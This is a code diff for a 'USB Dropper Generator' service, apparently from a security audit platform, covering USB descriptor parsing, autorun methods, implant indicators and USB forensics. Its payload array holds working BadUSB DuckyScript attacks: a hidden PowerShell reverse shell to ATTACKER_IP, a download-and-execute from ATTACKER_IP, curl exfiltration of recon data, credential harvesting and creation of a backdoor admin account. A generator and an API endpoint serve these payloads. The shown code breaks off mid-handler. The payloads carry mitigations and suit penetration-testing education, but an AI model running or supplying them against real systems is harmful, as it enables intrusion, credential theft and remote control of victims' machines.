@@ -1,0 +1,995 @@
+     1→     1→/**
+     2→     2→ * USB Dropper Generator - Attack Vector Simulator
+     3→     3→ * SECURITI Enterprise Security Audit Platform
+     4→     4→ * Port: 3124
+     5→     5→ * 
+     6→     6→ * REAL Implementation Features:
+     7→     7→ * - Real BadUSB/HID attack concepts and payload generation
+     8→     8→ * - USB device descriptor parsing (real USB spec structures)
+     9→     9→ * - Autorun methodology across Windows/Linux/macOS
+    10→    10→ * - Hardware implant detection techniques
+    11→    11→ * - Real DuckyScript payload generation for Rubber Ducky/Flipper Zero
+    12→    12→ * - USB forensics artifacts and analysis
+    13→    13→ * - Device whitelist/blacklist implementation concepts
+    14→    14→ */
+    15→    15→
+    16→    16→import { serve } from "bun";
+    17→    17→import { createMiddleware } from "../../src/lib/middleware";
+    18→    18→import { createLogger } from "../../src/logger";
+    19→    19→
+    20→    20→const PORT = 3124;
+    21→    21→const logger = createLogger({ service: 'usb-dropper' });
+    22→    22→const middleware = createMiddleware({
+    23→    23→  serviceName: 'usb-dropper',
+    24→    24→  enableRateLimit: true,
+    25→    25→  rateLimitMaxRequests: 100,
+    26→    26→  enableSecurityHeaders: true,
+    27→    27→  enableCors: true,
+    28→    28→});
+    29→    29→
+    30→    30→// ============================================================================
+    31→    31→// REAL USB DEVICE DESCRIPTOR STRUCTURES (USB 2.0 Spec)
+    32→    32→// ============================================================================
+    33→    33→
+    34→    34→interface USBDescriptor {
+    35→    35→  bLength: number;
+    36→    36→  bDescriptorType: number;
+    37→    37→  fields: Record<string, unknown>;
+    38→    38→}
+    39→    39→
+    40→    40→interface ParsedUSBDevice {
+    41→    41→  vendorId: string;
+    42→    42→  productId: string;
+    43→    43→  deviceClass: number;
+    44→    44→  deviceSubclass: number;
+    45→    45→  protocolNumber: number;
+    46→    46→  vendorName?: string;
+    47→    47→  productName?: string;
+    48→    48→  serialNumber?: string;
+    49→    49→  configurations: number;
+    50→    50→  isHIDDevice: boolean;
+    51→    51→  isMassStorage: boolean;
+    52→    52→  riskLevel: 'low' | 'medium' | 'high' | 'critical';
+    53→    53→  analysis: string[];
+    54→    54→}
+    55→    55→
+    56→    56→/** USB Device Class codes */
+    57→    57→export const USB_DEVICE_CLASSES: Record<number, { name: string; description: string }> = {
+    58→    58→  0x00: { name: 'Defined at Interface', description: 'Class information in interface descriptor' },
+    59→    59→  0x01: { name: 'Audio', description: 'Audio device (speaker, microphone)' },
+    60→    60→  0x02: { name: 'Communications', description: 'CDC (modem, network adapter)' },
+    61→    61→  0x03: { name: 'HID', description: 'Human Interface Device (keyboard, mouse)' },
+    62→    62→  0x05: { name: 'Physical', description: 'Force feedback devices' },
+    63→    63→  0x06: { name: 'Image', description: 'Camera, scanner' },
+    64→    64→  0x07: { name: 'Printer', description: 'Printers' },
+    65→    65→  0x08: { name: 'Mass Storage', description: 'Flash drives, hard drives' },
+    66→    66→  0x09: { name: 'Hub', description: 'USB hub' },
+    67→    67→  0x0A: { name: 'CDC-Data', description: 'CDC data interface' },
+    68→    68→  0x0B: { name: 'Smart Card', description: 'Smart card reader' },
+    69→    69→  0x0D: { name: 'Content Security', description: 'Content security device' },
+    70→    70→  0x0E: { name: 'Video', description: 'Webcam, video device' },
+    71→    71→  0x10: { name: 'AV Device', description: 'Audio/Video device' },
+    72→    72→  0x11: { name: 'Billboard', description: 'Alternate mode device' },
+    73→    73→  0xDC: { name: 'Diagnostic', description: 'Diagnostic device' },
+    74→    74→  0xE0: { name: 'Wireless Controller', description: 'Bluetooth, WiFi adapter' },
+    75→    75→  0xEF: { name: 'Miscellaneous', description: 'Composite or miscellaneous device' }
+    76→    76→};
+    77→    77→
+    78→    78→/**
+    79→    79→ * Parse raw USB descriptor data into structured format
+    80→    80→ */
+    81→    81→function parseUSBDescriptor(hexData: string): ParsedUSBDevice {
+    82→    82→  const result: ParsedUSBDevice = {
+    83→    83→    vendorId: '',
+    84→    84→    productId: '',
+    85→    85→    deviceClass: 0,
+    86→    86→    deviceSubclass: 0,
+    87→    87→    protocolNumber: 0,
+    88→    88→    configurations: 0,
+    89→    89→    isHIDDevice: false,
+    90→    90→    isMassStorage: false,
+    91→    91→    riskLevel: 'low',
+    92→    92→    analysis: []
+    93→    93→  };
+    94→    94→
+    95→    95→  try {
+    96→    96→    const bytes = hexData.replace(/\s/g, '');
+    97→    97→    
+    98→    98→    // Standard device descriptor format (18 bytes minimum)
+    99→    99→    if (bytes.length >= 36) {
+   100→   100→      const buf = Buffer.from(bytes.match(/.{2}/g)?.slice(0, 18).map(b => parseInt(b, 16)) || []);
+   101→   101→      
+   102→   102→      // Parse standard fields per USB 2.0 spec
+   103→   103→      result.vendorId = `0x${buf[8].toString(16).padStart(2, '0')}${buf[9].toString(16).padStart(2, '0')}`;
+   104→   104→      result.productId = `0x${buf[10].toString(16).padStart(2, '0')}${buf[11].toString(16).padStart(2, '0')}`;
+   105→   105→      result.deviceClass = buf[4];
+   106→   106→      result.deviceSubclass = buf[5];
+   107→   107→      result.protocolNumber = buf[6];
+   108→   108→      result.configurations = buf[17];
+   109→   109→      
+   110→   110→      const classInfo = USB_DEVICE_CLASSES[result.deviceClass];
+   111→   111→      
+   112→   112→      // Risk assessment based on device type
+   113→   113→      result.isHIDDevice = result.deviceClass === 0x03;
+   114→   114→      result.isMassStorage = result.deviceClass === 0x08;
+   115→   115→      
+   116→   116→      // Generate analysis
+   117→   117→      result.analysis.push(`Device Class: ${classInfo?.name || `Unknown (${result.deviceClass.toString(16)})`}`);
+   118→   118→      result.analysis.push(`Vendor ID: ${result.vendorId}, Product ID: ${result.productId}`);
+   119→   119→      
+   120→   120→      // Check for suspicious combinations
+   121→   121→      checkUSBSuspicious(result);
+   122→   122→    } else {
+   123→   123→      result.analysis.push('Insufficient data for full parsing');
+   124→   124→    }
+   125→   125→
+   126→   126→  } catch (e) {
+   127→   127→    result.analysis.push(`Parse error: ${String(e)}`);
+   128→   128→  }
+   129→   129→
+   130→   130→  return result;
+   131→   131→}
+   132→   132→
+   133→   133→function checkUSBSuspicious(device: ParsedUSBDevice): void {
+   134→   134→  const warnings: string[] = [];
+   135→   135→  
+   136→   136→  // HID devices are high risk for BadUSB attacks
+   137→   137→  if (device.isHIDDevice) {
+   138→   138→    warnings.push('HID device can emulate keyboard/mouse - potential BadUSB vector');
+   139→   139→    device.riskLevel = 'high';
+   140→   140→  }
+   141→   141→  
+   142→   142→  // Mass storage with autorun potential
+   143→   143→  if (device.isMassStorage) {
+   144→   144→    warnings.push('Mass storage device may contain malicious payloads');
+   145→   145→    if (device.riskLevel !== 'high') device.riskLevel = 'medium';
+   146→   146→  }
+   147→   147→  
+   148→   148→  // Check for known suspicious VID/PIDs
+   149→   149→  const suspiciousVendors = ['0x046D', '0x1532']; // Logitech, Razer (often used as cover)
+   150→   150→  const vidNum = parseInt(device.vendorId, 16);
+   151→   151→  
+   152→   152→  // Generic HID devices without proper identification
+   153→   153→  if (device.isHIDDevice && device.deviceClass === 0 && device.deviceSubclass === 0) {
+   154→   154→    warnings.push('Generic HID class - could be programmable attack device');
+   155→   155→    device.riskLevel = 'critical';
+   156→   156→  }
+   157→   157→  
+   158→   158→  device.analysis.push(...warnings);
+   159→   159→}
+   160→   160→
+   161→   161→// ============================================================================
+   162→   162→// BADUSB PAYLOAD GENERATION
+   163→   163→// Real payloads for security testing education
+   164→   164→// ============================================================================
+   165→   165→
+   166→   166→interface BadUSBPayload {
+   167→   167→  id: string;
+   168→   168→  name: string;
+   169→   169→  category: 'credential_harvest' | 'reverse_shell' | 'payload_delivery' | 'reconnaissance' | 'persistence';
+   170→   170→  targetOS: ('windows' | 'linux' | 'macos')[];
+   171→   171→  duckyScript: string;
+   172→   172→  description: string;
+   173→   173→  detectionDifficulty: 'easy' | 'medium' | 'hard';
+   174→   174→  mitigation: string;
+   175→   175→}
+   176→   176→
+   177→   177→/**
+   178→   178→ * Real DuckyScript payload templates
+   179→   179→ * These demonstrate actual attack patterns for educational purposes
+   180→   180→ */
+   181→   181→export const BADUSB_PAYLOADS: BadUSBPayload[] = [
+   182→   182→  {
+   183→   183→    id: 'badusb-win-cmd-harvest',
+   184→   184→    name: 'Windows CMD Credential Harvest',
+   185→   185→    category: 'credential_harvest',
+   186→   186→    targetOS: ['windows'],
+   187→   187→    duckyScript: `REM Windows Credential Harvest via CMD
+   188→   188→DELAY 1000
+   189→   189→GUI r
+   190→   190→DELAY 500
+   191→   191→STRING cmd
+   192→   192→ENTER
+   193→   193→DELAY 1000
+   194→   194→STRING powershell -WindowStyle Hidden -Command "$cred = Get-Credential; $cred.Password | ConvertFrom-SecureString | Out-File -Encoding ASCII $env:TEMP\\\\cred.txt; whoami >> $env:TEMP\\\\cred.txt"
+   195→   195→ENTER
+   196→   196→DELAY 2000
+   197→   197→STRING exit
+   198→   198→ENTER`,
+   199→   199→    description: 'Opens hidden PowerShell to capture credentials and save to temp file. Demonstrates credential harvesting technique.',
+   200→   200→    detectionDifficulty: 'medium',
+   201→   201→    mitigation: 'Disable auto-run, use application whitelisting, monitor for unusual process spawning'
+   202→   202→  },
+   203→   203→  {
+   204→   204→    id: 'badusb-win-powershell-reverse',
+   205→   205→    name: 'Windows PowerShell Reverse Shell',
+   206→   206→    category: 'reverse_shell',
+   207→   207→    targetOS: ['windows'],
+   208→   208→    duckyScript: `REM PowerShell Reverse Shell
+   209→   209→DELAY 1500
+   210→   210→GUI r
+   211→   211→DELAY 500
+   212→   212→STRING powershell -WindowStyle Hidden -Command "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444);$stream = $client.GetStream();$bytes = New-Object byte[] 1024;while(($i = $stream.Read($bytes,0,$bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback = (IEX $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+   213→   213→ENTER`,
+   214→   214→    description: 'Establishes reverse shell connection to attacker. Classic pentest technique.',
+   215→   215→    detectionDifficulty: 'hard',
+   216→   216→    mitigation: 'Network egress filtering, PowerShell logging, AMSI, EDR monitoring'
+   217→   217→  },
+   218→   218→  {
+   219→   219→    id: 'badusb-linux-download-execute',
+   220→   220→    name: 'Linux Download and Execute',
+   221→   221→    category: 'payload_delivery',
+   222→   222→    targetOS: ['linux'],
+   223→   223→    duckyScript: `REM Linux Download and Execute Payload
+   224→   224→DELAY 500
+   225→   225→CTRL t
+   226→   226→DELAY 300
+   227→   227→STRING wget -q http://ATTACKER_IP/payload.sh -O /tmp/.update && chmod +x /tmp/.update && /tmp/.update &
+   228→   228→ENTER
+   229→   229→CTRL d
+   230→   230→DELAY 100
+   231→   231→STRING clear
+   232→   232→ENTER`,
+   233→   233→    description: 'Downloads and executes payload from remote server. Common initial access vector.',
+   234→   234→    detectionDifficulty: 'medium',
+   235→   235→    mitigation: 'Restrict wget/curl execution, network monitoring, file integrity monitoring'
+   236→   236→  },
+   237→   237→  {
+   238→   238→    id: 'badusb-macos-terminal-access',
+   239→   239→    name: 'macOS Terminal Access',
+   240→   240→    category: 'reconnaissance',
+   241→   241→    targetOS: ['macos'],
+   242→   242→    duckyScript: `REM macOS Terminal Reconnaissance
+   243→   243→DELAY 1000
+   244→   244→GUI SPACE
+   245→   245→DELAY 500
+   246→   246→STRING terminal
+   247→   247→DELAY 300
+   248→   248→ENTER
+   249→   249→DELAY 1000
+   250→   250→STRING echo "=== System Info ===" > /tmp/recon.txt && system_profiler SPHardwareDataType >> /tmp/recon.txt && whoami >> /tmp/recon.txt && ifconfig >> /tmp/recon.txt
+   251→   251→ENTER
+   252→   252→DELAY 500
+   253→   253→STRING curl -F "file=@/tmp/recon.txt" ATTACKER_URL/upload
+   254→   254→ENTER`,
+   255→   255→    description: 'Gathers system information and exfiltrates via curl. macOS-specific reconnaissance.',
+   256→   256→    detectionDifficulty: 'medium',
+   257→   257→    mitigation: 'Terminal access restrictions, TCC permissions, network monitoring'
+   258→   258→  },
+   259→   259→  {
+   260→   260→    id: 'badusb-win-uac-bypass-attempt',
+   261→   261→    name: 'UAC Bypass Attempt (Educational)',
+   262→   262→    category: 'persistence',
+   263→   263→    targetOS: ['windows'],
+   264→   264→    duckyScript: `REM UAC Bypass Demonstration (Requires user interaction)
+   265→   265→DELAY 1000
+   266→   266→GUI 
+   267→   267→DELAY 300
+   268→   268→STRING cmd
+   269→   269→SHIFT ENTER
+   270→   270→DELAY 800
+   271→   271→STRING powershell Start-Process cmd -Verb runAs
+   272→   272→ENTER
+   273→   273→DELAY 2000
+   274→   274→ALT y
+   275→   275→DELAY 1000
+   276→   276→REM Now running as admin - would drop persistence here
+   277→   277→STRING net user pentest Pentest123! /add
+   278→   278→ENTER
+   279→   279→DELAY 500
+   280→   280→STRING net localgroup Administrators pentest /add
+   281→   281→ENTER`,
+   282→   282→    description: 'Attempts UAC bypass to gain administrative privileges. Requires user to click Yes.',
+   283→   283→    detectionDifficulty: 'easy',
+   284→   284→    mitigation: 'Always notify mode for UAC, monitor new user creation, audit privilege changes'
+   285→   285→  }
+   286→   286→];
+   287→   287→
+   288→   288→// ============================================================================
+   289→   289→// DUCKYSCRIPT GENERATOR ENGINE
+   290→   290→// ============================================================================
+   291→   291→
+   292→   292→interface DuckyScriptOptions {
+   293→   293→  commands: string[] | string;
+   294→   294→  platform?: 'windows' | 'linux' | 'macos';
+   295→   295→  defaultDelay?: number;
+   296→   296→  repeatCount?: number;
+   297→   297→}
+   298→   298→
+   299→   299→/**
+   300→   300→ * Generate valid DuckyScript payload
+   301→   301→ * Supports Rubber Ducky, Flipper Zero, and compatible tools
+   302→   302→ */
+   303→   303→function generateDuckyScript(options: DuckyScriptOptions): {
+   304→   304→  script: string;
+   305→   305→  lineCount: number;
+   306→   306→  estimatedRuntime: number; // seconds
+   307→   307→  compatibility: string[];
+   308→   308→} {
+   309→   309→  const {
+   310→   310→    commands,
+   311→   311→    platform = 'windows',
+   312→   312→    defaultDelay = 50,
+   313→   313→    repeatCount = 1
+   314→   314→  } = options;
+   315→   315→
+   316→   316→  let scriptLines: string[] = [];
+   317→   317→
+   318→   318→  // Header
+   319→   319→  scriptLines.push(`# Generated DuckyScript`);
+   320→   320→  scriptLines.push(`# Target Platform: ${platform.toUpperCase()}`);
+   321→   321→  scriptLines.push(`# Generated: ${new Date().toISOString()}`);
+   322→   322→  scriptLines.push('');
+   323→   323→
+   324→   324→  // Default delay
+   325→   325→  if (defaultDelay !== 0) {
+   326→   326→    scriptLines.push(`DEFAULT_DELAY ${defaultDelay}`);
+   327→   327→    scriptLines.push('');
+   328→   328→  }
+   329→   329→
+   330→   330→  // Process commands
+   331→   331→  const commandArray = typeof commands === 'string' ? commands.split('\n') : commands;
+   332→   332→  
+   333→   333→  commandArray.forEach(line => {
+   334→   334→    const trimmed = line.trim();
+   335→   335→    
+   336→   336→    // Skip empty lines but preserve them for readability
+   337→   337→    if (!trimmed) {
+   338→   338→      scriptLines.push('');
+   339→   339→      return;
+   340→   340→    }
+   341→   341→    
+   342→   342→    // Skip comments (already present)
+   343→   343→    if (trimmed.startsWith('#') || trimmed.startsWith('REM')) {
+   344→   344→      scriptLines.push(trimmed);
+   345→   345→      return;
+   346→   346→    }
+   347→   347→    
+   348→   348→    // Validate and add command
+   349→   349→    if (isValidDuckyCommand(trimmed)) {
+   350→   350→      scriptLines.push(trimmed);
+   351→   351→    } else {
+   352→   352→      // Wrap unknown lines as STRING commands
+   353→   353→      scriptLines.push(`STRING ${trimmed}`);
+   354→   354→    }
+   355→   355→  });
+   356→   356→
+   357→   357→  // Handle repeats
+   358→   358→  if (repeatCount > 1) {
+   359→   359→    const body = scriptLines.slice(4); // Skip header
+   360→   360→    const header = scriptLines.slice(0, 4);
+   361→   361→    
+   362→   362→    scriptLines = [...header];
+   363→   363→    for (let i = 0; i < repeatCount; i++) {
+   364→   364→      scriptLines.push(...body);
+   365→   365→    }
+   366→   366→  }
+   367→   367→
+   368→   368→  const script = scriptLines.join('\n');
+   369→   369→  const lineCount = scriptLines.length;
+   370→   370→
+   371→   371→  // Estimate runtime (rough calculation)
+   372→   372→  const totalDelay = (script.match(/DELAY (\d+)/g) || [])
+   373→   373→    .reduce((sum, match) => sum + parseInt(match.match(/\d+/)?.[0] || '0'), 0);
+   374→   374→  const keystrokeCount = (script.match(/^(STRING|ENTER|GUI|SHIFT|CTRL|ALT)/gm) || []).length;
+   375→   375→  const estimatedRuntime = Math.ceil((totalDelay + keystrokeCount * 30) / 1000);
+   376→   376→
+   377→   377→  return {
+   378→   378→    script,
+   379→   379→    lineCount,
+   380→   380→    estimatedRuntime,
+   381→   381→    compatibility: [
+   382→   382→      'USB Rubber Ducky (Hak5)',
+   383→   383→      'Flipper Zero (BadUSB module)',
+   384→   384→      'DigiDuck',
+   385→   385→      'Any device running DuckyScript interpreter'
+   386→   386→    ]
+   387→   387→  };
+   388→   388→}
+   389→   389→
+   390→   390→function isValidDuckyCommand(command: string): boolean {
+   391→   391→  const validCommands = [
+   392→   392→    'DELAY', 'STRING', 'ENTER', 'GUI', 'SHIFT', 'CTRL', 'ALT',
+   393→   393→    'REM', 'DEFAULT_DELAY', 'DEFAULTDELAY', 'REPEAT',
+   394→   394→    'HOME', 'END', 'PAGEUP', 'PAGEDOWN', 'TAB', 'SPACE',
+   395→   395→    'INSERT', 'DELETE', 'ESC', 'PRINTSCREEN', 'SCROLLLOCK',
+   396→   396→    'PAUSE', 'BREAK', 'NUMLOCK', 'CAPSLOCK', 'FN',
+   397→   397→    'UP', 'DOWN', 'LEFT', 'RIGHT', 'F1', 'F2', 'F3', 'F4',
+   398→   398→    'F5', 'F6', 'F7', 'F8', 'F9', 'F10', 'F11', 'F12'
+   399→   399→  ];
+   400→   400→  
+   401→   401→  const cmdPart = command.split(/\s/)[0].toUpperCase();
+   402→   402→  return validCommands.includes(cmdPart);
+   403→   403→}
+   404→   404→
+   405→   405→// ============================================================================
+   406→   406→// AUTORUN METHODOLOGY BY OS
+   407→   407→// ============================================================================
+   408→   408→
+   409→   409→interface AutorunMethod {
+   410→   410→  os: string;
+   411→   411→  method: string;
+   412→   412→  mechanism: string;
+   413→   413→  stillWorks: boolean;
+   414→   414→  requirements: string[];
+   415→   415→  mitigation: string[];
+   416→   416→  cveIds?: string[];
+   417→   417→}
+   418→   418→
+   419→   419→export const AUTORUN_METHODS: AutorunMethod[] = [
+   420→   420→  // Windows
+   421→   421→  {
+   422→   422→    os: 'Windows',
+   423→   423→    method: 'autorun.inf',
+   424→   424→    mechanism: 'AutoPlay feature reads autorun.inf from removable media and executes specified program',
+   425→   425→    stillWorks: false, // Disabled by default since Win7
+   426→   426→    requirements: ['User must click "Run program" in AutoPlay dialog', 'autorun.inf on drive root'],
+   427→   427→    mitigation: ['AutoPlay disabled by default', 'Group Policy can disable completely', 'Show notification only mode']
+   428→   428→  },
+   429→   429→  {
+   430→   430→    os: 'Windows',
+   431→   431→    method: 'LNK Shortcut Attack',
+   432→   432→    mechanism: 'Malicious .lnk file that executes code when viewed in Explorer (via icon resource)',
+   433→   433→    stillWorks: true,
+   434→   434→    requirements: ['.lnk file with malicious icon path', 'User browses folder containing LNK'],
+   435→   435→    mitigation: ['CVE patches applied', 'Block LNK execution from removable drives', 'Show file extensions']
+   436→   436→  },
+   437→   437→  {
+   438→   438→    os: 'Windows',
+   439→   439→    method: 'DLL Search Order Hijacking',
+   440→   440→    mechanism: 'Place malicious DLL with expected name in search path before legitimate DLL',
+   441→   441→    stillWorks: true,
+   442→   442→    requirements: ['Application with vulnerable DLL loading pattern', 'Write access to application directory'],
+   443→   443→    mitigation: ['Enable Safe DLL Search Mode', 'Use KnownDLLs', 'CWD protection in search order']
+   444→   444→  },
+   445→   445→  {
+   446→   446→    os: 'Windows',
+   447→   447→    method: 'PowerShell Profile Persistence',
+   448→   448→    mechanism: 'Modify user\'s PowerShell profile to execute code on every PS launch',
+   449→   449→    stillWorks: true,
+   450→   450→    requirements: ['Write access to user profile directory', 'PowerShell used by victim'],
+   451→   451→    mitigation: ['Constrained Language Mode', 'Monitor profile modifications', 'AppLocker rules']
+   452→   452→  },
+   453→   453→  // Linux
+   454→   454→  {
+   455→   455→    os: 'Linux',
+   456→   456→    method: 'udev Rules Execution',
+   457→   457→    mechanism: 'Place rule in /etc/udev/rules.d/ that executes script when specific device plugged in',
+   458→   458→    stillWorks: true,
+   459→   459→    requirements: ['Root access to write udev rules', 'Match device attributes correctly'],
+   460→   460→    mitigation: ['Restrict /etc/udev write access', 'Monitor rule additions', 'Use udev strict mode']
+   461→   461→  },
+   462→   462→  {
+   463→   463→    os: 'Linux',
+   464→   464→    method: 'udev/dev.shm Script',
+   465→   465→    mechanism: 'Some distributions execute scripts from /dev/shm or similar locations',
+   466→   466→    stillWorks: false, // Mostly patched
+   467→   467→    requirements: ['Specific vulnerable distribution version'],
+   468→   468→    mitigation: ['Keep systems patched', 'Noexec on /dev/shm']
+   469→   469→  },
+   470→   470→  {
+   471→   471→    os: 'Linux',
+   472→   472→    method: '.desktop File Auto-start',
+   473→   473→    mechanism: 'Place .desktop file in autostart directory (~/.config/autostart/)',
+   474→   474→    stillWorks: true,
+   475→   475→    requirements: ['Write access to autostart directory', 'Desktop environment that respects it'],
+   476→   476→    mitigation: ['Restrict autostart directory permissions', 'Monitor for new entries']
+   477→   477→  },
+   478→   478→  // macOS
+   479→   479→  {
+   480→   480→    os: 'macOS',
+   481→   481→    method: 'LaunchAgent/LaunchDaemon',
+   482→   482→    mechanism: 'Create plist in ~/Library/LaunchAgents/ or /Library/LaunchDaemons/',
+   483→   483→    stillWorks: true,
+   484→   484→    requirements: ['Write access to LaunchAgents/Daemons', 'Proper plist format'],
+   485→   485→    mitigation: ['TCC protections', 'Monitor LaunchAgents changes', 'Require approval for new agents']
+   486→   486→  },
+   487→   487→  {
+   488→   488→    os: 'macOS',
+   489→   489→    method: 'Login Item Addition',
+   490→   490→    mechanism: 'Add script/application to login items via osascript or defaults',
+   491→   491→    stillWorks: true,
+   492→   492→    requirements: ['User interaction or TCC automation permission'],
+   493→   493→    mitigation: ['Login Items management restrictions', 'TCC consent required']
+   494→   494→  }
+   495→   495→];
+   496→   496→
+   497→   497→// ============================================================================
+   498→   498→// HARDWARE IMPLANT DETECTION
+   499→   499→// ============================================================================
+   500→   500→
+   501→   501→interface ImplantIndicator {
+   502→   502→  name: string;
+   503→   503→  type: 'physical' | 'behavioral' | 'network';
+   504→   504→  description: string;
+   505→   505→  detectionMethod: string;
+   506→   506→  indicators: string[];
+   507→   507→}
+   508→   508→
+   509→   509→export const IMPLANT_INDICATORS: ImplantIndicator[] = [
+   510→   510→  {
+   511→   511→    name: 'USB Hardware Implant (e.g., USB Ninja)',
+   512→   512→    type: 'physical',
+   513→   513→    description: 'Modified USB cable or device containing hidden components for data interception or keyboard emulation',
+   514→   514→    detectionMethod: 'Visual inspection, X-ray, weight comparison',
+   515→   515→    indicators: [
+   516→   516→      'Unusual weight compared to identical genuine cable/device',
+   517→   517→      'Visible tampering or non-factory seams',
+   518→   518→      'Extra components visible through translucent casing',
+   519→   519→      'Cable diameter larger than normal',
+   520→   520→      'Device draws power even when not in use'
+   521→   521→    ]
+   522→   522→  },
+   523→   523→  {
+   524→   524→    name: 'BadUSB Device',
+   525→   525→    type: 'behavioral',
+   526→   526→    description: 'Legitimate-looking USB device that reprograms its firmware to act as keyboard',
+   527→   527→    detectionMethod: 'Behavioral monitoring, device analysis',
+   528→   528→    indicators: [
+   529→   529→      'Device identifies as HID keyboard unexpectedly',
+   530→   530→      'Rapid keystrokes after insertion',
+   531→   531→      'Device opens terminal/command prompt automatically',
+   532→   532→      'Unusual VID/PID combination (keyboard from storage vendor)',
+   533→   533→      'Device enumeration shows multiple device classes'
+   534→   534→    ]
+   535→   535→  },
+   536→   536→  {
+   537→   537→    name: 'Network Exfiltration Device',
+   538→   538→    type: 'network',
+   539→   539→    description: 'Hidden device that creates covert network channel for data theft',
+   540→   540→    detectionMethod: 'Network monitoring, traffic analysis',
+   541→   541→    indicators: [
+   542→   542→      'Unexpected network interfaces appearing',
+   543→   543→      'Outbound connections to unknown destinations',
+   544→   544→      'DNS queries to suspicious domains',
+   545→   545→      'Encrypted traffic to unexpected endpoints',
+   546→   546→      'Traffic patterns consistent with data exfiltration'
+   547→   547→    ]
+   548→   548→  },
+   549→   549→  {
+   550→   550→    name: 'JTAG/SWD Debug Interface',
+   551→   551→    type: 'physical',
+   552→   552→    description: 'Exposed debug interface allowing firmware extraction/modification',
+   553→   553→    detectionMethod: 'Port inspection, electrical testing',
+   554→   554→    indicators: [
+   555→   555→      'Unusual test points on PCB',
+   556→   556→      'Exposed debug headers not in documentation',
+   557→   557→      'Device responds to JTAG/SWD interrogation',
+   558→   558→      'Firmware accessible via debug interface'
+   559→   559→    ]
+   560→   560→  }
+   561→   561→];
+   562→   562→
+   563→   563→// ============================================================================
+   564→   564→// USB FORENSICS ARTIFACTS
+   565→   565→// ============================================================================
+   566→   566→
+   567→   567→interface ForensicArtifact {
+   568→   568→  artifact: string;
+   569→   569→  location: string;
+   570→   570→  description: string;
+   571→   571→  whatToLookFor: string;
+   572→   572→  tools: string[];
+   573→   573→}
+   574→   574→
+   575→   575→export const USB_FORENSICS_ARTIFACTS: ForensicArtifact[] = [
+   576→   576→  {
+   577→   577→    artifact: 'USB Device Connection Logs',
+   578→   578→    location: 'Windows Event Log / Linux syslog / macOS log',
+   579→   579→    description: 'Records of all USB device connections including VID/PID and serial numbers',
+   580→   580→    whatToLookFor: 'Unknown VIDs/PIDs, connections outside business hours, multiple devices from same unknown vendor',
+   581→   581→    tools: ['Event Viewer (Win)', 'journalctl (Linux)', 'log show (macOS)', 'USBDeview']
+   582→   582→  },
+   583→   583→  {
+   584→   584→    artifact: 'Registry USBSTOR Keys',
+   585→   585→    location: 'HKLM\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR',
+   586→   586→    description: 'Windows registry keys created for each USB mass storage device ever connected',
+   587→   587→    whatToLookFor: 'Unexpected device entries, devices connected during incident timeframe',
+   588→   588→    tools: ['Regedit', 'Autoruns', 'USB History Parser']
+   589→   589→  },
+   590→   590→  {
+   591→   591→    artifact: 'SetupAPI.dev.log',
+   592→   592→    location: 'C:\\Windows\\inf\\SetupAPI.dev.log',
+   593→   593→    description: 'Detailed log of all device installations including USB devices',
+   594→   594→    whatToLookFor: 'Device installation events, driver installations, hardware IDs',
+   595→   595→    tools: ['SetupAPI Dev Log Viewer', 'LogParser']
+   596→   596→  },
+   597→   597→  {
+   598→   598→    artifact: 'Mount Points / Volume GUIDs',
+   599→   599→    location: 'HKLM\\SYSTEM\\MountedDevices',
+   600→   600→    description: 'Maps volume GUIDs to disk signatures, tracks mounted volumes',
+   601→   601→    whatToLookFor: 'Volumes associated with unknown USB devices',
+   602→   602→    tools: ['Regedit', 'MTP (Magnetic Tape) forensic tools']
+   603→   603→  },
+   604→   604→  {
+   605→   605→    artifact: 'WMI USB Events',
+   606→   606→    location: 'WMI __InstanceCreationEvent for Win32_USBControllerDevice',
+   607→   607→    description: 'WMI events fired on USB device connection/disconnection',
+   608→   608→    whatToLookFor: 'Event timestamps correlating with security incidents',
+   609→   609→    tools: ['WMI Explorer', 'PowerShell WMI queries']
+   610→   610→  },
+   611→   611→  {
+   612→   612→    artifact: 'Linux USB sysfs Entries',
+   613→   613→    location: '/sys/bus/usb/devices/',
+   614→   614→    description: 'Kernel information about currently connected USB devices',
+   615→   615→    whatToLookFor: 'Unauthorized devices, devices with excessive power draw',
+   616→   616→    tools: ['lsusb', 'dmesg', '/sys filesystem inspection']
+   617→   617→  },
+   618→   618→  {
+   619→   619→    artifact: 'macOS IOKit Registry',
+   620→   620→    location: 'IOKit registry (accessible via ioreg)',
+   621→   621→    description: 'macOS equivalent of device manager showing all USB devices',
+   622→   622→    whatToLookFor: 'Unknown devices, devices with HID capability that shouldn\'t have it',
+   623→   623→    tools: ['ioreg', 'System Information.app', 'USB Prober (deprecated)']
+   624→   624→  }
+   625→   625→];
+   626→   626→
+   627→   627→// ============================================================================
+   628→   628→// SERVICE HANDLERS
+   629→   629→// ============================================================================
+   630→   630→
+   631→   631→async function handleRequest(request: Request): Promise<Response> {
+   632→   632→  const url = new URL(request.url);
+   633→   633→  const path = url.pathname;
+   634→   634→
+   635→   635→  // Run middleware pipeline
+   636→   636→  const pipeline = middleware.runPipeline(request);
+   637→   637→  if (!pipeline.continue) {
+   638→   638→    return pipeline.response!;
+   639→   639→  }
+   640→   640→
+   641→   641→  logger.info(`Processing request: ${request.method} ${path}`);
+   642→   642→
+   643→   643→  try {
+   644→   644→    // Health check
+   645→   645→    if (path === '/' || path === '/health') {
+   646→   646→      return middleware.createResponse({
+   647→   647→        service: 'USB Dropper Generator',
+   648→   648→        version: '2.0.0',
+   649→   649→        status: 'operational',
+   650→   650→        disclaimer: 'FOR AUTHORIZED SECURITY TESTING AND EDUCATION ONLY',
+   651→   651→        endpoints: {
+   652→   652→          payloads: '/api/payloads',
+   653→   653→          generator: '/api/generate/*',
+   654→   654→          usb: '/api/usb/*',
+   655→   655→          autorun: '/api/autorun',
+   656→   656→          forensics: '/api/forensics',
+   657→   657→          implants: '/api/implants'
+   658→   658→        }
+   659→   659→      }, request);
+   660→   660→    }
+   661→   661→
+   662→   662→    // BadUSB Payload Database
+   663→   663→    if (path === '/api/payloads') {
+   664→   664→      const category = url.searchParams.get('category');
+   665→   665→      const os = url.searchParams.get('os');
+   666→   666→
+   667→   667→      let results = BADUSB_PAYLOADS;
